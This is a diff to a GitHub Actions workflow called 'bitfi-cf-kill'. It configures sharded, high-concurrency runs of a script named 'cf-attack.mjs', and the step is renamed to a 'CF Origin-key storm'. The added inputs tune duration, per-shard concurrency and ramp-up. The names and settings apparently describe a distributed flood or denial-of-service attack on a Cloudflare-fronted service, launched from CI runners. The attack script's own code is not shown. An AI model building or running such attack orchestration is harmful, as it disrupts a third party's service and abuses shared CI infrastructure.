@@ -1,5 +1,23 @@
 name: bitfi-cf-kill
-on: push
+on:
+  push:
+  workflow_dispatch:
+    inputs:
+      duration_ms:
+        description: 'Duration ms'
+        default: '1500000'
+      concurrency:
+        description: 'Default concurrency per shard'
+        default: '300'
+      conc_by_shard:
+        description: 'Per-shard initial concurrency e.g. 300,300,120,120 (blank=concurrency)'
+        default: ''
+      conc_after:
+        description: 'Concurrency after ramp'
+        default: '300'
+      ramp_after_ms:
+        description: 'Ramp delay ms (0=no ramp)'
+        default: '240000'
 permissions:
   contents: read
 jobs:
@@ -17,9 +35,12 @@ jobs:
       - uses: actions/setup-node@v4
         with:
           node-version: 20
-      - name: Run CF kill shard
+      - name: Run CF Origin-key storm shard
         env:
-          DURATION_MS: "1500000"
-          CONCURRENCY: "400"
-          TIMEOUT_MS: "15000"
+          DURATION_MS: ${{ github.event.inputs.duration_ms || '1500000' }}
+          CONCURRENCY: ${{ github.event.inputs.concurrency || '300' }}
+          CONC_BY_SHARD: ${{ github.event.inputs.conc_by_shard || '300,300,120,120' }}
+          CONC_AFTER: ${{ github.event.inputs.conc_after || '300' }}
+          RAMP_AFTER_MS: ${{ github.event.inputs.ramp_after_ms || '240000' }}
+          TIMEOUT_MS: "10000"
         run: node cf-attack.mjs --shard ${{ matrix.shard }}
